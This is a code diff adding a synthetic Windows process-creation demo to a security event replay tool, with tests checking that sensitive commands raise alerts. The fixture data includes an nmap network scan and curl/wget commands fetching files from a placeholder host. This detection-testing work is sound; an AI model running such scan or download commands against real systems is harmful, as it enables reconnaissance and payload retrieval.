@@ -4,6 +4,7 @@
 //!   sentinel-replay --database sentinel.db --demo
 //!   sentinel-replay --database sentinel.db --linux-demo
 //!   sentinel-replay --database sentinel.db --exec-demo
+//!   sentinel-replay --database sentinel.db --win-exec-demo
 //!   sentinel-replay --database sentinel.db --generation lab-1 event1.xml event2.xml
 
 use std::env;
@@ -21,9 +22,11 @@ const LOGON_SUCCESS_TEMPLATE: &str =
     include_str!("../../../../crates/protocol/tests/fixtures/4624.xml");
 const LOGON_FAILURE_TEMPLATE: &str =
     include_str!("../../../../crates/protocol/tests/fixtures/4625.xml");
+const PROCESS_CREATION_TEMPLATE: &str =
+    include_str!("../../../../crates/protocol/tests/fixtures/4688.xml");
 
 const USAGE: &str = "\
-usage: sentinel-replay --database FILE [--generation NAME] --demo | --linux-demo | --exec-demo | FILE.xml... [--help] [--version]
+usage: sentinel-replay --database FILE [--generation NAME] --demo | --linux-demo | --exec-demo | --win-exec-demo | FILE.xml... [--help] [--version]
 
 --database defaults to sentinel.db.
 --demo generates a fresh synthetic Windows dataset (successful/failed logons
@@ -32,6 +35,8 @@ and a failed-burst-then-success sequence) covering the last few hours.
 records normalized through the Linux source parser.
 --exec-demo generates a synthetic sudo journal dataset with benign and
 sensitive command executions normalized through the Linux source parser.
+--win-exec-demo generates a synthetic Windows 4688 process-creation dataset
+with benign and sensitive command executions parsed from Event Log XML.
 -h, --help     print this help to stdout and exit
 -V, --version  print version to stdout and exit";
 
@@ -42,6 +47,7 @@ struct Options {
     demo: bool,
     linux_demo: bool,
     exec_demo: bool,
+    win_exec_demo: bool,
     files: Vec<PathBuf>,
 }
 
@@ -58,6 +64,7 @@ fn parse_args<I: IntoIterator<Item = String>>(args: I) -> Result<Parsed, String>
     let mut demo = false;
     let mut linux_demo = false;
     let mut exec_demo = false;
+    let mut win_exec_demo = false;
     let mut files = Vec::new();
     let mut args = args.into_iter();
     while let Some(arg) = args.next() {
@@ -72,6 +79,7 @@ fn parse_args<I: IntoIterator<Item = String>>(args: I) -> Result<Parsed, String>
             "--demo" => demo = true,
             "--linux-demo" => linux_demo = true,
             "--exec-demo" => exec_demo = true,
+            "--win-exec-demo" => win_exec_demo = true,
             "--help" | "-h" => return Ok(Parsed::Help),
             "--version" | "-V" => return Ok(Parsed::Version),
             other if other.starts_with("--") => return Err(format!("unknown option {other}")),
@@ -81,15 +89,18 @@ fn parse_args<I: IntoIterator<Item = String>>(args: I) -> Result<Parsed, String>
     let modes = usize::from(demo)
         + usize::from(linux_demo)
         + usize::from(exec_demo)
+        + usize::from(win_exec_demo)
         + usize::from(!files.is_empty());
     if modes == 0 {
         return Err(
-            "provide --demo, --linux-demo, --exec-demo or one or more XML files".to_string(),
+            "provide --demo, --linux-demo, --exec-demo, --win-exec-demo or one or more XML files"
+                .to_string(),
         );
     }
     if modes > 1 {
         return Err(
-            "choose only one of --demo, --linux-demo, --exec-demo or XML files".to_string(),
+            "choose only one of --demo, --linux-demo, --exec-demo, --win-exec-demo or XML files"
+                .to_string(),
         );
     }
     let generation =
@@ -100,6 +111,7 @@ fn parse_args<I: IntoIterator<Item = String>>(args: I) -> Result<Parsed, String>
         demo,
         linux_demo,
         exec_demo,
+        win_exec_demo,
         files,
     }))
 }
@@ -459,6 +471,153 @@ fn exec_demo_entries(now: DateTime<Utc>, generation: &str) -> Vec<(JournalEntry,
         .collect()
 }
 
+struct WinExecDemoEvent {
+    offset_minutes: i64,
+    account: &'static str,
+    account_id: &'static str,
+    process_name: &'static str,
+    command_line: &'static str,
+    parent_name: &'static str,
+    elevation: &'static str,
+}
+
+/// Deterministic Windows 4688 process-creation script relative to `now`.
+/// Mixes benign processes with elevated and limited sensitive commands for the
+/// same host/account so they group into one execution incident.
+fn win_exec_demo_script() -> Vec<WinExecDemoEvent> {
+    vec![
+        WinExecDemoEvent {
+            offset_minutes: 45,
+            account: "j.doe",
+            account_id: "S-1-5-21-100-200-300-1002",
+            process_name: r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            command_line: r#""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoProfile -Command Get-ChildItem"#,
+            parent_name: r"C:\Windows\explorer.exe",
+            elevation: "%%1936",
+        },
+        WinExecDemoEvent {
+            offset_minutes: 33,
+            account: "j.doe",
+            account_id: "S-1-5-21-100-200-300-1002",
+            process_name: r"C:\Tools\nmap.exe",
+            command_line: r#""C:\Tools\nmap.exe" -sS 198.51.100.0/24"#,
+            parent_name: r"C:\Windows\System32\cmd.exe",
+            elevation: "%%1937",
+        },
+        WinExecDemoEvent {
+            offset_minutes: 21,
+            account: "j.doe",
+            account_id: "S-1-5-21-100-200-300-1002",
+            process_name: r"C:\Windows\System32\curl.exe",
+            command_line: r#""C:\Windows\System32\curl.exe" -s https://example.invalid/collect -o out.bin"#,
+            parent_name: r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            elevation: "%%1937",
+        },
+        WinExecDemoEvent {
+            offset_minutes: 12,
+            account: "j.doe",
+            account_id: "S-1-5-21-100-200-300-1002",
+            process_name: r"C:\Program Files\Git\mingw64\bin\wget.exe",
+            command_line: r#""C:\Program Files\Git\mingw64\bin\wget.exe" https://example.invalid/tools.zip"#,
+            parent_name: r"C:\Windows\System32\cmd.exe",
+            elevation: "%%1938",
+        },
+        WinExecDemoEvent {
+            offset_minutes: 7,
+            account: "j.doe",
+            account_id: "S-1-5-21-100-200-300-1002",
+            process_name: r"C:\Windows\System32\notepad.exe",
+            command_line: r#""C:\Windows\System32\notepad.exe" notes.txt"#,
+            parent_name: r"C:\Windows\explorer.exe",
+            elevation: "%%1936",
+        },
+        WinExecDemoEvent {
+            offset_minutes: 4,
+            account: "alice",
+            account_id: "S-1-5-21-100-200-300-1001",
+            process_name: r"C:\Windows\System32\notepad.exe",
+            command_line: r#""C:\Windows\System32\notepad.exe""#,
+            parent_name: r"C:\Windows\explorer.exe",
+            elevation: "%%1936",
+        },
+        WinExecDemoEvent {
+            offset_minutes: 2,
+            account: "j.doe",
+            account_id: "S-1-5-21-100-200-300-1002",
+            process_name: r"C:\Windows\System32\systeminfo.exe",
+            command_line: r#""C:\Windows\System32\systeminfo.exe""#,
+            parent_name: r"C:\Windows\System32\cmd.exe",
+            elevation: "%%1936",
+        },
+    ]
+}
+
+fn render_4688_xml(record_id: u64, occurred: DateTime<Utc>, event: &WinExecDemoEvent) -> String {
+    let time = occurred.to_rfc3339_opts(SecondsFormat::Millis, true);
+    PROCESS_CREATION_TEMPLATE
+        .replace(
+            "<EventRecordID>1732</EventRecordID>",
+            &format!("<EventRecordID>{record_id}</EventRecordID>"),
+        )
+        .replace("2026-01-10T15:08:22.2500000Z", &time)
+        .replace(
+            "<Data Name=\"SubjectUserSid\">S-1-5-21-100-200-300-1001</Data>",
+            &format!("<Data Name=\"SubjectUserSid\">{}</Data>", event.account_id),
+        )
+        .replace(
+            "<Data Name=\"SubjectUserName\">j.doe</Data>",
+            &format!("<Data Name=\"SubjectUserName\">{}</Data>", event.account),
+        )
+        .replace(
+            "<Data Name=\"NewProcessId\">0x1f40</Data>",
+            &format!(
+                "<Data Name=\"NewProcessId\">0x{:x}</Data>",
+                0x1f40 + record_id - 5000
+            ),
+        )
+        .replace(
+            "<Data Name=\"NewProcessName\">C:\\Tools\\nmap.exe</Data>",
+            &format!(
+                "<Data Name=\"NewProcessName\">{}</Data>",
+                event.process_name
+            ),
+        )
+        .replace(
+            "<Data Name=\"TokenElevationType\">%%1937</Data>",
+            &format!(
+                "<Data Name=\"TokenElevationType\">{}</Data>",
+                event.elevation
+            ),
+        )
+        .replace(
+            "<Data Name=\"CommandLine\">C:\\Tools\\nmap.exe -sS 198.51.100.0/24</Data>",
+            &format!("<Data Name=\"CommandLine\">{}</Data>", event.command_line),
+        )
+        .replace(
+            "<Data Name=\"ParentProcessName\">C:\\Windows\\System32\\cmd.exe</Data>",
+            &format!(
+                "<Data Name=\"ParentProcessName\">{}</Data>",
+                event.parent_name
+            ),
+        )
+}
+
+fn win_exec_demo_events(now: DateTime<Utc>, generation: &str) -> Vec<(String, DateTime<Utc>)> {
+    win_exec_demo_script()
+        .into_iter()
+        .enumerate()
+        .map(|(index, event)| {
+            let record_id = 5000 + index as u64;
+            let occurred = now - Duration::minutes(event.offset_minutes);
+            let xml = render_4688_xml(record_id, occurred, &event);
+            let parsed = parse_event_xml(&xml, generation).expect("4688 demo fixture must parse");
+            assert_eq!(parsed.user.name.as_deref(), Some(event.account));
+            let received = occurred + Duration::milliseconds(240 + index as i64);
+            (xml, received)
+        })
+        .collect()
+}
+
 fn main() -> ExitCode {
     let options = match parse_args(env::args().skip(1)) {
         Ok(Parsed::Run(options)) => options,
@@ -561,6 +720,27 @@ fn main() -> ExitCode {
                 }
             };
             match store.admit(&event, &raw, received) {
+                Ok(Admission::Inserted) => admitted += 1,
+                Ok(Admission::Duplicate) => duplicates += 1,
+                Ok(Admission::Conflict) => conflicts += 1,
+                Err(error) => {
+                    eprintln!("cannot admit demo record: {error}");
+                    failed += 1;
+                }
+            }
+        }
+    } else if options.win_exec_demo {
+        let now = Utc::now();
+        for (xml, received) in win_exec_demo_events(now, &options.generation) {
+            let event = match parse_event_xml(&xml, &options.generation) {
+                Ok(event) => event,
+                Err(error) => {
+                    eprintln!("cannot parse generated demo record: {error}");
+                    failed += 1;
+                    continue;
+                }
+            };
+            match store.admit(&event, &xml, received) {
                 Ok(Admission::Inserted) => admitted += 1,
                 Ok(Admission::Duplicate) => duplicates += 1,
                 Ok(Admission::Conflict) => conflicts += 1,
@@ -674,6 +854,18 @@ mod tests {
         assert!(!exec_options.linux_demo);
         assert!(exec_options.files.is_empty());
 
+        let Parsed::Run(win_exec_options) =
+            parse_args(args(&["--database", "win-exec.db", "--win-exec-demo"])).unwrap()
+        else {
+            panic!("expected run options");
+        };
+        assert_eq!(win_exec_options.database, PathBuf::from("win-exec.db"));
+        assert!(win_exec_options.win_exec_demo);
+        assert!(!win_exec_options.demo);
+        assert!(!win_exec_options.linux_demo);
+        assert!(!win_exec_options.exec_demo);
+        assert!(win_exec_options.files.is_empty());
+
         assert!(parse_args(args(&[]))
             .unwrap_err()
             .contains("provide --demo"));
@@ -687,6 +879,12 @@ mod tests {
             .unwrap_err()
             .contains("choose only one"));
         assert!(parse_args(args(&["--exec-demo", "event.xml"]))
+            .unwrap_err()
+            .contains("choose only one"));
+        assert!(parse_args(args(&["--win-exec-demo", "--exec-demo"]))
+            .unwrap_err()
+            .contains("choose only one"));
+        assert!(parse_args(args(&["--win-exec-demo", "event.xml"]))
             .unwrap_err()
             .contains("choose only one"));
         assert!(parse_args(args(&["--bogus"]))
@@ -971,6 +1169,124 @@ mod tests {
             assert_eq!(alert.evidence.len(), 1);
             assert_eq!(alert.evidence[0].role, "trigger");
             assert_eq!(alert.alert.source_ip, "");
+        }
+        drop(store);
+        for suffix in ["", "-wal", "-shm"] {
+            let mut file = path.clone().into_os_string();
+            file.push(suffix);
+            let _ = fs::remove_file(PathBuf::from(file));
+        }
+    }
+    #[test]
+    fn win_exec_demo_dataset_parses_4688_source_records() {
+        let now = "2026-12-22T12:00:00Z".parse::<DateTime<Utc>>().unwrap();
+        let generated = win_exec_demo_events(now, "win-exec-test");
+        assert_eq!(generated.len(), 7);
+
+        let mut events = Vec::new();
+        for (xml, received) in &generated {
+            let event = parse_event_xml(xml, "win-exec-test").unwrap();
+            assert!(*received <= now);
+            assert!(event.timestamp <= now);
+            assert_eq!(event.event.code, "4688");
+            assert_eq!(event.event.outcome, Outcome::Success);
+            assert!(event.event.category.contains(&EventCategory::Process));
+            assert_eq!(event.sentinel.source, "windows.security");
+            assert_eq!(
+                event.sentinel.provider,
+                "Microsoft-Windows-Security-Auditing"
+            );
+            assert_eq!(event.host.name, "lab-win-01");
+            assert_eq!(event.source.ip, None);
+            assert!(event.process.is_some());
+            events.push(event);
+        }
+
+        let nmap = events
+            .iter()
+            .find(|event| {
+                event.process.as_ref().and_then(|p| p.name.as_deref()) == Some("nmap.exe")
+            })
+            .expect("nmap process event");
+        let process = nmap.process.as_ref().unwrap();
+        assert_eq!(process.name.as_deref(), Some("nmap.exe"));
+        assert_eq!(process.executable.as_deref(), Some(r"C:\Tools\nmap.exe"));
+        assert_eq!(process.elevated, Some(true));
+        assert_eq!(process.parent_name.as_deref(), Some("cmd.exe"));
+        assert_eq!(nmap.user.name.as_deref(), Some("j.doe"));
+
+        let limited_wget = events
+            .iter()
+            .find(|event| {
+                event.process.as_ref().and_then(|p| p.name.as_deref()) == Some("wget.exe")
+            })
+            .expect("wget process event");
+        assert_eq!(limited_wget.process.as_ref().unwrap().elevated, Some(false));
+        assert_eq!(limited_wget.user.name.as_deref(), Some("j.doe"));
+
+        let alice = events
+            .iter()
+            .filter(|event| event.user.name.as_deref() == Some("alice"))
+            .count();
+        assert_eq!(alice, 1);
+    }
+
+    #[test]
+    fn win_exec_demo_dataset_creates_one_execution_incident_with_three_alerts() {
+        let now = "2026-12-22T12:00:00Z".parse::<DateTime<Utc>>().unwrap();
+        let path = std::env::temp_dir().join(format!(
+            "sentinel-replay-win-exec-demo-{}-{}.db",
+            std::process::id(),
+            now.timestamp_millis()
+        ));
+        let mut store = Store::open(&path).unwrap();
+        for (xml, received) in win_exec_demo_events(now, "win-exec-test") {
+            let event = parse_event_xml(&xml, "win-exec-test").unwrap();
+            assert_eq!(
+                store.admit(&event, &xml, received).unwrap(),
+                Admission::Inserted
+            );
+        }
+        let health = store.health().unwrap();
+        assert_eq!(health.fact_count, 7);
+        assert_eq!(health.open_gaps, 0);
+
+        let code_4688 = store
+            .query_events(&EventQuery {
+                codes: vec!["4688".to_string()],
+                limit: 200,
+                ..EventQuery::default()
+            })
+            .unwrap();
+        assert_eq!(code_4688.items.len(), 7);
+
+        let incidents = store.incidents(10).unwrap();
+        assert_eq!(incidents.len(), 1);
+        assert_eq!(incidents[0].host, "lab-win-01");
+        assert_eq!(incidents[0].account, "j.doe");
+        assert_eq!(incidents[0].rule_family, "execution");
+        assert_eq!(incidents[0].severity, RiskLevel::High);
+        assert_eq!(incidents[0].risk_score, 65);
+        assert_eq!(incidents[0].alert_count, 3);
+
+        let alerts = store.alerts(None, 10).unwrap();
+        assert_eq!(alerts.len(), 3);
+        assert!(alerts
+            .iter()
+            .all(|alert| alert.rule_id == "sensitive_command_execution"));
+        assert!(alerts.iter().all(|alert| alert.matched_count == 1));
+        assert!(alerts.iter().all(|alert| alert.source_ip.is_empty()));
+        let muted = alerts
+            .iter()
+            .find(|alert| alert.account == "j.doe" && alert.risk_level == RiskLevel::Medium)
+            .expect("limited wget alert");
+        assert_eq!(muted.risk_score, 50);
+
+        let detail = store.incident_detail(incidents[0].id).unwrap().unwrap();
+        assert_eq!(detail.alerts.len(), 3);
+        for alert in &detail.alerts {
+            assert_eq!(alert.evidence.len(), 1);
+            assert_eq!(alert.evidence[0].role, "trigger");
         }
         drop(store);
         for suffix in ["", "-wal", "-shm"] {
